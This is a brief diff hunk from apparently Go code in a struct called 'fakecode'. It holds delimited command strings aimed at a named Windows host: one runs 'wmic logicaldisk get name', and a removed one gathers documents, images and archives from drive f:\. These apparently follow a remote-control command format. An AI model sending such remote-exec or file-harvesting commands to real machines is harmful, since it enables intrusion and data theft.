@@ -48,7 +48,7 @@ type fakecode struct{
 
 
     string +="^^_^^`DESKTOP-571C7NI_192.168.1.100,exec`wmic logicaldisk get name`^^_^^" 
-    string +="^^_^^`DESKTOP-571C7NI_192.168.1.100,get_all`f:\`png;jpg;pdf;txt;one;rar;zip`^^_^^" 
+
 
 
 
